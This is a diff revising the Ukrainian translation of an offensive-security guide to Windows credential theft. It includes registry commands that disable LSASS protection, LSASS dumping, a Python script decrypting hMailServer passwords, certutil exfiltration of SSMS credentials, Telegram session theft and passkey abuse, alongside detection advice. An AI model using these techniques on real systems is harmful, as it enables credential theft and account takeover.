+Цей інструмент можна використовувати для вилучення облікових даних із пам’яті. Завантажити його можна тут: [http://www.ampliasecurity.com/research/windows-credentials-editor/](https://www.ampliasecurity.com/research/windows-credentials-editor/)
 
 ### fgdump
 
@@ -345,7 +345,7 @@ fgdump.exe
 
 ### PwDump
 
-Витягування облікових даних із файлу SAM
+Вилучення облікових даних із файлу SAM
 
 ```
 You can find this binary inside Kali, just do: locate pwdump.exe
@@ -357,13 +357,13 @@ type outpwdump
 
 Завантажте його звідси:[ http://www.tarasco.org/security/pwdump_7](http://www.tarasco.org/security/pwdump_7) і просто **запустіть** — паролі буде вилучено.
 
-## Збір даних із неактивних RDP-сеансів і послаблення засобів безпеки
+## <span class="translation-source-anchor" id="mining-idle-rdp-sessions-and-weakening-security-controls"></span>Збір даних про неактивні сеанси RDP і послаблення засобів безпеки
 
-FinalDraft RAT від Ink Dragon містить tasker `DumpRDPHistory`, методи якого стануть у пригоді будь-якому red-teamer:<sup>[[3]](#references)</sup>
+RAT FinalDraft від Ink Dragon містить таскер `DumpRDPHistory`, методи якого стануть у пригоді будь-якому фахівцю з тестування на проникнення:<sup>[[3]](#references)</sup>
 
-### Збір телеметрії в стилі DumpRDPHistory
+### <span class="translation-source-anchor" id="dumprdphistory-style-telemetry-collection"></span>Збір телеметрії в стилі DumpRDPHistory
 
-* **Цілі вихідних RDP-підключень** — проаналізуйте кожен профіль користувача в `HKU\<SID>\SOFTWARE\Microsoft\Terminal Server Client\Servers\*`. Кожен підрозділ реєстру зберігає ім’я сервера, `UsernameHint` і час останнього запису. Логіку FinalDraft можна відтворити за допомогою PowerShell:
+* **Цілі вихідних підключень RDP** — проаналізуйте кожен користувацький розділ реєстру за адресою `HKU\<SID>\SOFTWARE\Microsoft\Terminal Server Client\Servers\*`. У кожному підрозділі зберігаються ім’я сервера, `UsernameHint` і час останнього запису. Логіку FinalDraft можна відтворити за допомогою PowerShell:
 
   ```powershell
   Get-ChildItem HKU:\ | Where-Object { $_.Name -match "S-1-5-21" } | ForEach-Object {
@@ -376,7 +376,7 @@ FinalDraft RAT від Ink Dragon містить tasker `DumpRDPHistory`, мет�
   }
   ```
 
-* **Докази вхідних RDP-підключень** — перевірте журнал `Microsoft-Windows-TerminalServices-LocalSessionManager/Operational` на наявність подій з ID **21** (успішний вхід) і **25** (відключення), щоб визначити, хто адміністрував машину:
+* **Докази вхідних підключень RDP** — виконайте запит до журналу `Microsoft-Windows-TerminalServices-LocalSessionManager/Operational` для пошуку подій з ідентифікаторами **21** (успішний вхід) і **25** (відключення), щоб визначити, хто адміністрував цей комп’ютер:
 
   ```powershell
   Get-WinEvent -LogName "Microsoft-Windows-TerminalServices-LocalSessionManager/Operational" \
@@ -384,9 +384,9 @@ FinalDraft RAT від Ink Dragon містить tasker `DumpRDPHistory`, мет�
     | Select-Object TimeCreated,@{n='User';e={$_.Properties[1].Value}},@{n='IP';e={$_.Properties[2].Value}}
   ```
 
-Коли з’ясуєте, який Domain Admin регулярно підключається, зніміть дамп LSASS (за допомогою LalsDumper/Mimikatz), поки його **відключена** сесія ще існує. CredSSP + резервний перехід на NTLM залишають його verifier і токени в LSASS, звідки їх можна повторно використати через SMB/WinRM, щоб отримати `NTDS.dit` або закріпитися на контролерах домену.
+Дізнавшись, який адміністратор домену регулярно підключається, злийте LSASS (за допомогою LalsDumper/Mimikatz), поки його сеанс у стані **відключення** ще існує. Резервний механізм CredSSP + NTLM залишає в LSASS дані перевірки та токени, які згодом можна повторно використати через SMB/WinRM, щоб отримати `NTDS.dit` або закріпитися на контролерах домену.
 
-### Пониження рівня захисту реєстру, націлені на FinalDraft
+### <span class="translation-source-anchor" id="registry-downgrades-targeted-by-finaldraft"></span>Зміни реєстру, націлені на FinalDraft
 
 Цей самий імплант також змінює кілька ключів реєстру, щоб спростити викрадення облікових даних:<sup>[[3]](#references)</sup>
 
@@ -397,18 +397,18 @@ reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v DSRMAdminLogonBehavior /t R
 reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL /t REG_DWORD /d 0 /f
 ```
 
-* `DisableRestrictedAdmin=1` вимикає Restricted Admin для вхідних підключень RDP; це **не** вмикає pass-the-hash через цей режим. Значення `0` дозволяє Restricted Admin на цільовому комп’ютері, але клієнт має надіслати запит `/RestrictedAdmin` або використовувати політику, яка вимагає Restricted Admin.<sup>[[14]](#references)</sup> Сам по собі хеш не надає віддалених прав адміністратора; див. [передумови автентифікації RDP](../../network-services-pentesting/pentesting-rdp.md).<sup>[[15]](#references)</sup>
-* `LocalAccountTokenFilterPolicy=1` вимикає фільтрацію токенів UAC, завдяки чому локальні адміністратори отримують необмежені токени через мережу.
-* `DSRMAdminLogonBehavior=2` дає змогу адміністратору DSRM входити в систему, коли DC працює, надаючи зловмисникам ще один вбудований обліковий запис із високими привілеями.
-* `RunAsPPL=0` знімає захист LSASS PPL, що значно спрощує доступ до пам’яті для інструментів дампу, як-от LalsDumper.
+* `DisableRestrictedAdmin=1` вимикає Restricted Admin для вхідних підключень RDP; це **не** дає змоги виконувати pass-the-hash у цьому режимі. Якщо задати значення `0`, на цільовому комп’ютері стане доступним Restricted Admin, але клієнт має вказати `/RestrictedAdmin` або використовувати політику, яка вимагає Restricted Admin.<sup>[[14]](#references)</sup> Самого хешу недостатньо, щоб отримати права віддаленого адміністратора; див. [передумови автентифікації RDP](../../network-services-pentesting/pentesting-rdp.md).<sup>[[15]](#references)</sup>
+* `LocalAccountTokenFilterPolicy=1` вимикає фільтрацію токенів UAC, тож локальні адміністратори отримують необмежені токени під час мережевих підключень.
+* `DSRMAdminLogonBehavior=2` дає змогу адміністратору DSRM входити в систему, коли контролер домену працює, надаючи зловмисникам ще один вбудований обліковий запис із високими привілеями.
+* `RunAsPPL=0` вимикає захист LSASS PPL, значно спрощуючи доступ до пам’яті для засобів зливання даних, як-от LalsDumper.
 
-## Облікові дані конфігурації hMailServer (після компрометації)
+## <span class="translation-source-anchor" id="hmailserver-configuration-credentials-post-compromise"></span>Облікові дані в конфігурації hMailServer (після компрометації)
 
-Перевірте точні файли конфігурації `C:\Program Files\hMailServer\Bin\hMailServer.ini`, `C:\Program Files (x86)\hMailServer\Bin\hMailServer.ini` і `C:\ProgramData\hMailServer\hMailServer.ini` відповідно до структури інсталяції. Непорожнє значення `[Security] AdministratorPassword=`, доступне для читання, — це хеш пароля адміністратора hMailServer; воно не є доказом наявності пароля адміністратора Windows. Якщо ці облікові дані вдасться отримати, для переходу до облікового запису Windows необхідно незалежно підтвердити повторне використання пароля та права на вхід.
+Перевірте відповідні файли конфігурації `C:\Program Files\hMailServer\Bin\hMailServer.ini`, `C:\Program Files (x86)\hMailServer\Bin\hMailServer.ini` і `C:\ProgramData\hMailServer\hMailServer.ini` залежно від способу встановлення. Якщо значення `[Security] AdministratorPassword=` доступне для читання й не порожнє, це хеш пароля адміністратора hMailServer, а не доказ наявності пароля адміністратора Windows. Якщо цей обліковий секрет буде відновлено, перехід до облікового запису Windows потребує незалежно підтвердженого повторного використання пароля та прав на вхід.
 
-В інсталяціях, що використовують базу даних SQL CE, окреме значення `[Database] Password=` у файлі INI захищає базу даних. У застарілих інсталяціях це значення зашифроване Blowfish зі статичним ключем `THIS_KEY_IS_NOT_SECRET` і перестановкою порядку байтів у 4-байтових словах. Скористайтеся шістнадцятковим рядком із файлу INI та цим фрагментом Python:<sup>[[2]](#references)</sup>
+Для інсталяцій, що використовують базу даних SQL CE, окреме значення `[Database] Password=` у файлі INI захищає базу даних. У застарілих інсталяціях це значення зашифровано алгоритмом Blowfish зі статичним ключем `THIS_KEY_IS_NOT_SECRET` і перестановкою порядку байтів у 4-байтових словах. Використайте шістнадцятковий рядок із файлу INI у цьому фрагменті коду Python:<sup>[[2]](#references)</sup>
 
-Спочатку переконайтеся, що поточний обліковий запис має доступ на читання **і** до файлу INI, і до відповідної бази даних SQL CE `.sdf`. Пароль із файлу INI захищає базу даних; він відрізняється від хешів облікових записів поштових скриньок, що зберігаються в ній. Переглядайте або оновлюйте **копію** бази даних, яка використовується, ніколи не працюйте з активним файлом.
+Спершу переконайтеся, що поточний обліковий запис може читати **і файл INI, і відповідну базу даних SQL CE** `.sdf`. Пароль у файлі INI захищає базу даних; він відрізняється від хешів паролів облікових записів поштових скриньок, що зберігаються в ній. Перевіряйте або оновлюйте **копію** бази даних, яка використовується, а не робочий файл.
 
 ```python
 from Crypto.Cipher import Blowfish
@@ -423,7 +423,7 @@ plain = swap4(Blowfish.new(key, Blowfish.MODE_ECB).decrypt(swap4(enc))).rstrip(b
 print(plain.decode())
 ```
 
-Маючи пароль у відкритому вигляді, скопіюйте базу даних SQL CE, щоб уникнути блокування файлу, завантажте 32-бітний провайдер і за потреби оновіть базу даних, перш ніж запитувати хеші:
+Маючи пароль у відкритому вигляді, скопіюйте базу даних SQL CE, щоб уникнути блокування файлу, завантажте 32-бітний постачальник даних і за потреби оновіть базу перед запитом хешів:
 
 ```powershell
 Copy-Item "C:\Program Files (x86)\hMailServer\Database\hMailServer.sdf" C:\Windows\Temp\
@@ -434,44 +434,44 @@ $conn = New-Object System.Data.SqlServerCe.SqlCeConnection("Data Source=C:\Windo
 $cmd = $conn.CreateCommand(); $cmd.CommandText = "SELECT accountaddress,accountpassword FROM hm_accounts"; $cmd.ExecuteReader()
 ```
 
-The `accountpassword` стовпець використовує формат хешу hMailServer (режим hashcat `1421`). Зламаний пароль поштової скриньки дає змогу перейти до облікового запису Windows лише тоді, коли цей пароль повторно використовується локальним/доменним обліковим записом, який має необхідні права для віддаленого входу.
+У стовпці `accountpassword` використовується формат хешу hMailServer (режим hashcat `1421`). Зламаний пароль поштової скриньки дає змогу перейти до облікового запису Windows лише тоді, коли цей пароль повторно використовується для локального або доменного облікового запису, а цей обліковий запис має необхідні права на віддалений вхід.
 
-## Перехоплення callback-функції входу LSA (LsaApLogonUserEx2)
+## <span class="translation-source-anchor" id="lsa-logon-callback-interception-lsaaplogonuserex2"></span>Перехоплення зворотного виклику входу LSA (LsaApLogonUserEx2)
 
-Деякі інструменти перехоплюють **паролі для входу у відкритому вигляді**, перехоплюючи callback-функцію входу LSA `LsaApLogonUserEx2`. Ідея полягає в тому, щоб перехопити або обгорнути callback-функцію пакета автентифікації та зібрати облікові дані **під час входу** (до хешування), а потім записати їх на диск або повернути оператору. Зазвичай це реалізовано як допоміжний компонент, що впроваджується в LSA або реєструється в ньому, а потім записує кожну успішну подію інтерактивного/мережевого входу разом з іменем користувача, доменом і паролем.<sup>[[1]](#references)</sup>
+Деякі інструменти перехоплюють **паролі для входу у відкритому вигляді** , перехоплюючи зворотний виклик входу LSA `LsaApLogonUserEx2`. Ідея полягає в тому, щоб перехопити або обгорнути зворотний виклик пакета автентифікації, аби облікові дані фіксувалися **під час входу** (до хешування), а потім записувалися на диск або передавалися оператору. Зазвичай це реалізується за допомогою допоміжного засобу, який впроваджується в LSA або реєструється в ньому, а потім записує кожну успішну подію інтерактивного або мережевого входу разом з ім’ям користувача, доменом і паролем.<sup>[[1]](#references)</sup>
 
-Операційні примітки:
-- Щоб завантажити допоміжний компонент у шлях автентифікації, потрібні права локального адміністратора/SYSTEM.
-- Перехоплені облікові дані з’являються лише під час входу (інтерактивного, RDP, службового або мережевого — залежно від перехоплювача).
+Примітки щодо роботи:
+- Щоб завантажити допоміжний засіб у шлях автентифікації, потрібні права локального адміністратора або SYSTEM.
+- Перехоплені облікові дані з’являються лише під час входу (інтерактивного, через RDP, службового або мережевого — залежно від перехоплювача).
 
-## Облікові дані збережених підключень SSMS (sqlstudio.bin)
+## <span class="translation-source-anchor" id="ssms-saved-connection-credentials-sqlstudiobin"></span>Збережені облікові дані підключень SSMS (sqlstudio.bin)
 
-SQL Server Management Studio (SSMS) зберігає інформацію про збережені підключення в користувацькому файлі `sqlstudio.bin`. Спеціалізовані засоби дампу можуть розібрати цей файл і відновити збережені облікові дані SQL. В оболонках, які повертають лише вивід команд, файл часто ексфільтрують, кодуючи його в Base64 і виводячи до stdout.<sup>[[1]](#references)</sup>
+SQL Server Management Studio (SSMS) зберігає інформацію про збережені підключення в користувацькому файлі `sqlstudio.bin`. Спеціалізовані засоби для дампу можуть розібрати цей файл і відновити збережені облікові дані SQL. У командних оболонках, які повертають лише результат виконання команд, файл часто викрадають, кодувавши його у Base64 і вивівши в stdout.<sup>[[1]](#references)</sup>
 
 ```cmd
 certutil -encode sqlstudio.bin sqlstudio.b64
 type sqlstudio.b64
 ```
 
-На боці оператора перебудуйте файл і запустіть dumper локально, щоб відновити облікові дані:
+На боці оператора відновіть файл і запустіть засіб для дампу локально, щоб відновити облікові дані:
 
 ```bash
 base64 -d sqlstudio.b64 > sqlstudio.bin
 ```
 
-## Крадіжка сесії браузера та cookie через Chrome DevTools Protocol
+## <span class="translation-source-anchor" id="browser-session-and-cookie-theft-via-chrome-devtools-protocol"></span>Викрадення сеансів браузера та файлів cookie через Chrome DevTools Protocol
 
 {{#ref}}
 ../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md#enabling-cdp-inside-a-live-chromium-process
 {{#endref}}
 
-## Крадіжка сесії Telegram Desktop `tdata`
+## <span class="translation-source-anchor" id="telegram-desktop-tdata-session-theft"></span>Викрадення сеансів Telegram Desktop із `tdata`
 
-Telegram Desktop зберігає дані авторизації та стан облікового запису в каталозі **`tdata`**. Скопійовану сесію можна завантажити за допомогою сумісних інструментів, щоб пройти автентифікацію без пароля облікового запису, поки ця авторизація залишається дійсною; якщо ввімкнено шифрування локальних даних, викрадачу також потрібен код доступу. Після цього автентифікована сесія може надати доступ до даних ідентифікації, метаданих діалогів і членства, повідомлень та медіафайлів для завантаження.<sup>[[10]](#references)</sup>
+Telegram Desktop зберігає дані авторизації та стан облікового запису в каталозі **`tdata`** . Скопійований сеанс можна завантажити за допомогою сумісного інструмента для автентифікації без пароля облікового запису, доки авторизація залишається чинною; якщо ввімкнено шифрування локальних даних, викрадачеві також потрібен пароль-код. Автентифікований сеанс може надати доступ до даних про особу, метаданих діалогів і членства, повідомлень та медіафайлів для завантаження.<sup>[[10]](#references)</sup>
 
-### Виявлення та отримання
+### <span class="translation-source-anchor" id="discovery-and-acquisition"></span>Виявлення та отримання
 
-Шукайте як у встановлених, так і в портативних варіантах; назви пакетів Microsoft Store відрізняються, тому переберіть каталоги пакетів, що містять `TelegramMessenge`, і перевірте їхнє піддерево `LocalCache\Roaming`.<sup>[[10]](#references)</sup>
+Шукайте в інстальованих і портативних каталогах; назви пакетів Microsoft Store відрізняються, тому перелічіть каталоги пакетів, що містять `TelegramMessenge`, і перевірте їхнє піддерево `LocalCache\Roaming`.<sup>[[10]](#references)</sup>
 
 ```powershell
 # Standard Telegram Desktop installation
@@ -486,34 +486,34 @@ Get-ChildItem "$env:LOCALAPPDATA\Packages" -Directory |
 Get-ChildItem C:\ -Recurse -Directory -Filter tdata -ErrorAction SilentlyContinue
 ```
 
-Якщо звичайне читання не вдається, а токен процесу **вже містить і має ввімкнений** `SeBackupPrivilege`, доступ із підтримкою резервного копіювання може слугувати запасним варіантом; він не надає привілей і не підвищує рівень доступу процесу. `CreateFileW` із `FILE_FLAG_BACKUP_SEMANTICS` може запитувати семантику резервного копіювання/відновлення та обходити перевірки безпеки файлів, якщо в токені є необхідні привілеї, але сам по собі цей прапорець не обходить несумісне блокування спільного доступу.<sup>[[10]](#references)[[11]](#references)</sup>
+Якщо звичайне читання не вдається, а маркер процесу **вже містить і має ввімкнений** `SeBackupPrivilege`, доступ із підтримкою резервного копіювання є запасним варіантом; він не надає привілей і не підвищує рівень прав процесу. `CreateFileW` із `FILE_FLAG_BACKUP_SEMANTICS` може запитувати семантику резервного копіювання/відновлення та обходити перевірки безпеки файлів за наявності необхідних привілеїв маркера, але сам прапорець не долає несумісне блокування спільного доступу.<sup>[[10]](#references)[[11]](#references)</sup>
 
-Для файлів, заблокованих під час роботи системи, створіть/прочитайте **Volume Shadow Copy**; для файлів, доступ до яких обмежено ACL, `robocopy /B` використовує режим резервного копіювання та обходить ACL файлів і каталогів.<sup>[[10]](#references)[[12]](#references)</sup>
+Для файлів, заблокованих під час роботи, створіть/прочитайте **тіньову копію тому**; для файлів, доступ до яких обмежено ACL, `robocopy /B` використовує режим резервного копіювання та обходить ACL файлів і каталогів.<sup>[[10]](#references)[[12]](#references)</sup>
 
 ```cmd
 whoami /priv
 robocopy "%APPDATA%\Telegram Desktop\tdata" "C:\Temp\tdata" /E /B
 ```
 
-Імплант, який економить пропускну здатність, може спочатку надіслати лише перелік шляхів до файлів, отримати ідентифікатор знімка та перелік шляхів, які вже зберігаються на C2, а потім завантажити лише відсутні файли. Тому навіть невеликі інкрементні передавання після рекурсивного переліку `tdata` можуть свідчити про успішне викрадення сесії.<sup>[[10]](#references)</sup>
+Щоб заощадити пропускну здатність, імплант може спершу надіслати лише перелік шляхів до файлів, отримати ідентифікатор знімка разом зі шляхами, які вже зберігаються на C2, і завантажити лише відсутні файли. Отже, невеликі інкрементні передавання після рекурсивного переліку `tdata` усе ще можуть свідчити про успішне викрадення сеансу.<sup>[[10]](#references)</sup>
 
-### Виявлення та локалізація загрози
+### <span class="translation-source-anchor" id="detection-and-containment"></span>Виявлення та стримування
 
-Корелюйте рекурсивний доступ до `tdata` з боку процесу, що не належить Telegram, із ввімкненням `SeBackupPrivilege`, відкриттям файлів із семантикою резервного копіювання, активністю VSS або дочірнім процесом `robocopy.exe`, що використовує `/B`. Також шукайте швидке перерахування вмісту `%APPDATA%` і `%LOCALAPPDATA%\Packages`, за яким ідуть вихідні з’єднання з того самого процесу. Після компрометації скористайтеся **Settings → Devices** (або **Privacy & Security → Active Sessions**), щоб завершити невідомі сесії; саме лише ввімкнення двоетапної перевірки не відкликає вже викрадену авторизацію.<sup>[[10]](#references)[[13]](#references)</sup>
+Встановлюйте кореляцію між рекурсивним доступом до `tdata` з боку процесу, не пов’язаного з Telegram, і ввімкненням `SeBackupPrivilege`, відкриттям файлів із семантикою резервного копіювання, активністю VSS або дочірнім процесом `robocopy.exe` із параметром `/B`. Також шукайте швидкий перебір і `%APPDATA%`, і `%LOCALAPPDATA%\Packages`, за яким ідуть вихідні з’єднання того самого процесу. Після компрометації скористайтеся розділом **Налаштування → Пристрої** (або **Приватність і безпека → Активні сеанси**), щоб завершити невідомі сеанси; саме лише ввімкнення двоетапної перевірки не відкликає вже викрадену авторизацію.<sup>[[10]](#references)[[13]](#references)</sup>
 
-## Викрадення passkeys / облікових даних WebAuthn із Chrome у Windows
+## <span class="translation-source-anchor" id="passkeys--webauthn-credential-theft-from-chrome-on-windows"></span>Викрадення ключів доступу / облікових даних WebAuthn із Chrome у Windows
 
-Якщо вдалося отримати виконання коду від імені **користувача-жертви** на хості Windows, де використовуються **Chrome + синхронізовані passkeys у Google Password Manager**, passkeys стають цікавою ціллю після експлуатації навіть **без прав адміністратора/SYSTEM**.<sup>[[4]](#references)</sup>
+Якщо на хості Windows отримано виконання коду від імені **користувача-жертви** , який використовує **Chrome + синхронізовані ключі доступу в Google Менеджері паролів**, ключі доступу стають цікавою ціллю після експлуатації — навіть **без прав адміністратора/SYSTEM**.<sup>[[4]](#references)</sup>
 
-### Цікаві локальні артефакти
+### <span class="translation-source-anchor" id="interesting-local-artifacts"></span>Цікаві локальні артефакти
 
 ```text
 %LocalAppData%\Google\Chrome\User Data\<Profile>\Sync Data\LevelDB
 %LocalAppData%\Google\Chrome\User Data\<Profile>\passkey_enclave_state
 ```
 
-- **`Sync Data\LevelDB`** зберігає записи **`WebauthnCredentialSpecifics`**, закодовані у protobuf. Процес того самого користувача може перелічити **RP ID**, **username**, **credential ID** та зашифрований матеріал приватного ключа синхронізованих passkeys.<sup>[[5]](#references)</sup>
-- **`passkey_enclave_state`** зберігає стан реєстрації локального пристрою, зокрема **`wrapped_identity_private_key`** і загорнутий секрет, який використовується для відновлення синхронізованих облікових даних.<sup>[[4]](#references)</sup>
+- **`Sync Data\LevelDB`** містить записи **`WebauthnCredentialSpecifics`** , закодовані у форматі protobuf. Процес того самого користувача може перелічити **ідентифікатор RP**, **ім’я користувача**, **ідентифікатор облікових даних** і зашифрований матеріал приватного ключа для синхронізованих ключів доступу.<sup>[[5]](#references)</sup>
+- **`passkey_enclave_state`** зберігає дані про реєстрацію локального пристрою, зокрема **`wrapped_identity_private_key`** і загорнутий секрет, потрібний для відновлення синхронізованих облікових даних.<sup>[[4]](#references)</sup>
 
 Швидка перевірка:
 
@@ -523,9 +523,9 @@ Get-ChildItem "$env:LOCALAPPDATA\Google\Chrome\User Data" -Recurse -Force |
   Select-Object FullName, Length, LastWriteTime
 ```
 
-### TPM-прив’язаними key blob усе ще можна зловживати як локальним оракулом підпису
+### <span class="translation-source-anchor" id="tpm-bound-key-blobs-can-still-be-abused-as-a-local-signing-oracle"></span>Прив’язані до TPM блоки ключів усе ще можна зловживати як локальним оракулом підпису
 
-Якщо браузер експортує ключ ідентифікації, захищений TPM, як **`NCRYPT_OPAQUE_KEY_BLOB`** і зберігає цей blob у доступному користувачеві стані, шкідливому ПЗ **не потрібно** витягувати сирий приватний ключ. Воно може просто повторно імпортувати blob на **тому самому пристрої** й попросити локальний TPM підписати дані, контрольовані зловмисником:<sup>[[4]](#references)[[6]](#references)</sup>
+Якщо браузер експортує ключ ідентифікації, захищений TPM, у форматі **`NCRYPT_OPAQUE_KEY_BLOB`** і зберігає цей блок у стані, доступному користувачеві, шкідливому ПЗ **не** потрібно діставати вихідний приватний ключ. Достатньо повторно імпортувати блок на **тому самому комп’ютері** й попросити локальний TPM підписати дані, контрольовані зловмисником:<sup>[[4]](#references)[[6]](#references)</sup>
 
 ```c
 NCryptOpenStorageProvider(...)
@@ -533,53 +533,53 @@ NCryptImportKey(..., NCRYPT_OPAQUE_KEY_BLOB, ...)
 NCryptSignHash(...)
 ```
 
-Це означає, що **прив’язка до апаратного забезпечення унеможливлює експорт за межі пристрою, але не використання тим самим користувачем на скомпрометованій кінцевій точці**.
+Це означає, що **прив’язка до обладнання запобігає експорту за межі пристрою, але не використанню від імені того самого користувача на скомпрометованому пристрої**.
 
-### Практичні шляхи зловживання
+### <span class="translation-source-anchor" id="practical-abuse-paths"></span>Практичні способи зловживання
 
-1. **Pass-ta-key / ретрансляція ідентичності пристрою**<sup>[[4]](#references)</sup>
-   - Перелічити `WebauthnCredentialSpecifics` у LevelDB Chrome.
-   - Розпочати вхід за допомогою passkey та отримати свіжий WebAuthn challenge.
-   - Використати викрадений blob `wrapped_identity_private_key` на TPM жертви, щоб підписати прив’язку запиту cloud-authenticator.
-   - Ретранслювати отриману assertion до relying party.
-   - Це особливо цінно, коли RP приймає `userVerification=preferred` або не відхиляє assertions із **`UV=0`**.
-2. **Перехоплення незавершеного UV-ключа**<sup>[[4]](#references)</sup>
-   - Примусово запустити повторне налаштування, видаливши `passkey_enclave_state` або надіславши коректну підписану операцію `device/forget`.
-   - Якщо після налаштування пристрій залишається у стані **`uv_key_pending`**, зареєструвати контрольований зловмисником публічний UV-ключ.
-   - Якщо провайдер не перевіряє атестацію / походження нового UV-ключа із захищеного апаратного забезпечення, подальші підписи ключем зловмисника вважатимуться такими, що мають **`UV=1`**.
-3. **Викрадення master secret / відновлення SDS**<sup>[[4]](#references)</sup>
-   - Примусово запустити відновлення або повторне приєднання, щоб Chrome отримав master secret синхронізованих passkey.
-   - Стежити за повторним створенням/модифікацією `passkey_enclave_state`, а потім зняти дамп пам’яті Chrome, поки у відкритому вигляді зберігається **секрет домену безпеки (SDS)**.
-   - Використати відновлений SDS для розшифрування зашифрованих полів у кожному записі `WebauthnCredentialSpecifics` і відновити переносні приватні WebAuthn-ключі.
+1. **Ретрансляція ключа доступу / ідентифікатора пристрою**<sup>[[4]](#references)</sup>
+   - Перелічіть `WebauthnCredentialSpecifics` у LevelDB Chrome.
+   - Розпочніть вхід за допомогою ключа доступу й отримайте новий виклик WebAuthn.
+   - Використайте викрадений блок `wrapped_identity_private_key` на TPM жертви, щоб підписати прив’язку запиту хмарного автентифікатора.
+   - Передайте отримане твердження стороні, що покладається на автентифікацію.
+   - Це особливо цінно, коли RP приймає `userVerification=preferred` або не відхиляє твердження з **`UV=0`**.
+2. **Перехоплення ключа UV в очікуванні**<sup>[[4]](#references)</sup>
+   - Примусово запустіть повторне налаштування, видаливши `passkey_enclave_state` або надіславши коректну підписану операцію `device/forget`.
+   - Якщо після налаштування пристрій переходить у стан **`uv_key_pending`**, зареєструйте відкритий ключ UV, контрольований зловмисником.
+   - Якщо постачальник не перевіряє атестацію / походження нового ключа UV із захищеного апаратного забезпечення, подальші підписи ключем зловмисника вважаються **`UV=1`**.
+3. **Викрадення головного секрету / секрету SDS під час відновлення**<sup>[[4]](#references)</sup>
+   - Примусово запустіть відновлення або повторне приєднання, щоб Chrome отримав головний секрет синхронізованих ключів доступу.
+   - Стежте за повторним створенням або зміною `passkey_enclave_state`, а потім зніміть дамп пам’яті Chrome, поки в ній міститься відкритий текст **секрету домену безпеки (SDS)** .
+   - Використайте відновлений SDS, щоб розшифрувати зашифровані поля в кожному записі `WebauthnCredentialSpecifics` і відновити переносні закриті ключі WebAuthn.
 
-### Ідеї для DFIR / виявлення
+### <span class="translation-source-anchor" id="dfir--detection-ideas"></span>Ідеї для DFIR / виявлення
 
-- Відстежувати **видалення/повторне створення** `passkey_enclave_state`.<sup>[[4]](#references)</sup>
-- Сповіщати про аномальний доступ до Chrome **`Sync Data\LevelDB`** з боку небраузерних процесів.
-- Сповіщати про **дампи пам’яті Chrome** або підозрілий доступ до пам’яті між процесами.
-- Розслідувати повторювані запити **Google Password Manager на PIN-код відновлення** або неочікуване повторне налаштування.
-- Пам’ятайте, що WebAuthn **`signCount`** часто не допомагає виявити синхронізовані passkey, оскільки його значення може залишатися незмінним, тож класичне виявлення клонів є ненадійним.
+- Відстежуйте **видалення/повторне створення** `passkey_enclave_state`.<sup>[[4]](#references)</sup>
+- Створюйте сповіщення про аномальний доступ до **`Sync Data\LevelDB`** Chrome з боку процесів, що не є браузером.
+- Створюйте сповіщення про **дампи пам’яті Chrome** або підозрілий доступ до пам’яті між процесами.
+- Розслідуйте випадки повторного появлення запитів на **PIN-код відновлення Google Password Manager** або неочікуваного повторного налаштування.
+- Пам’ятайте, що WebAuthn **`signCount`** часто не допомагає для синхронізованих ключів доступу, оскільки може залишатися незмінним, тож класичне виявлення клонів ненадійне.
 
 
 
 ## <span class="translation-source-anchor" id="references"></span>Джерела
 
-- [1] [Unit 42 – Розслідування багаторічних непомічених операцій, спрямованих на важливі сектори](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
-- [2] [0xdf – HTB/VulnLab JobTwo: фішинг через Word VBA macro із використанням SMTP → розшифрування облікових даних hMailServer → Veeam CVE-2023-27532 для отримання SYSTEM](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
-- [3] [Check Point Research – Усередині Ink Dragon: розкриття ретрансляційної мережі та внутрішньої роботи прихованої наступальної операції](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
-- [4] [Unit 42 – Pass the Passkey: нова поверхня атаки в безпарольній автентифікації](https://unit42.paloaltonetworks.com/passwordless-authentication-security-risks/)
+- [1] [Unit 42 – Розслідування багаторічних непомічених операцій проти важливих секторів](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
+- [2] [0xdf – HTB/VulnLab JobTwo: фішинг через макрос Word VBA і SMTP → розшифрування облікових даних hMailServer → Veeam CVE-2023-27532 для отримання SYSTEM](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
+- [3] [Check Point Research — Усередині Ink Dragon: розкриття ретрансляційної мережі та внутрішньої будови прихованої наступальної операції](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
+- [4] [Unit 42 – Передай ключ доступу: нова поверхня атаки в безпарольній автентифікації](https://unit42.paloaltonetworks.com/passwordless-authentication-security-risks/)
 - [5] [Chromium – `webauthn_credential_specifics.proto`](https://chromium.googlesource.com/chromium/src/+/main/components/sync/protocol/webauthn_credential_specifics.proto)
 - [6] [Microsoft – `NCryptCreatePersistedKey` / сховище ключів CNG](https://learn.microsoft.com/en-us/windows/win32/api/ncrypt/nf-ncrypt-ncryptcreatepersistedkey)
-- [7] [0xWord – Злам Windows: атаки на системи й мережі Microsoft](https://0xword.com/es/libros/99-hacking-windows-ataques-a-sistemas-y-redes-microsoft.html)
-- [8] [Як насправді працює сховище даних Active Directory: усередині NTDS.dit (частина 1)](https://blog.chrisse.se/?p=762)
-- [9] [en.hackndo.com - Віддалене отримання дампу Lsass із паролями](https://en.hackndo.com/remote-lsass-dump-passwords)
-- [10] [Kaspersky Securelist – Armored Likho розширює свій арсенал кібершпигунства за допомогою набору інструментів Still](https://securelist.com/armored-likho-still-toolkit/121033)
-- [11] [Microsoft Learn – функція CreateFileW і `FILE_FLAG_BACKUP_SEMANTICS`](https://learn.microsoft.com/en-us/windows/win32/api/fileapi/nf-fileapi-createfilew)
-- [12] [Microsoft Learn – режим резервного копіювання Robocopy `/B`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/robocopy)
-- [13] [Telegram FAQ – завершення активних сеансів](https://telegram.org/faq)
+- [7] [0xWord – Злам Windows: атаки на системи та мережі Microsoft](https://0xword.com/es/libros/99-hacking-windows-ataques-a-sistemas-y-redes-microsoft.html)
+- [8] [Як насправді працює сховище даних Active Directory: що всередині NTDS.dit (частина 1)](https://blog.chrisse.se/?p=762)
+- [9] [en.hackndo.com — віддалене отримання дампу паролів LSASS](https://en.hackndo.com/remote-lsass-dump-passwords)
